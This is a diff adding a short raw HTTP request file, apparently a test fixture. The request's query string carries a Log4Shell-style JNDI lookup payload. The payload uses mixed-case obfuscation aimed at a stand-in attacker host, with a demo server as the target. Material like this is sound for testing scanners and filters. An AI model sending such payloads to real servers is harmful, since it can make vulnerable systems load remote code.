@@ -1,0 +1,4 @@
+GET /a?url=${jNdI:iIoP://eViL.tLd/A} HTTP/1.1
+Host: demo.example.com
+Connection: close
+
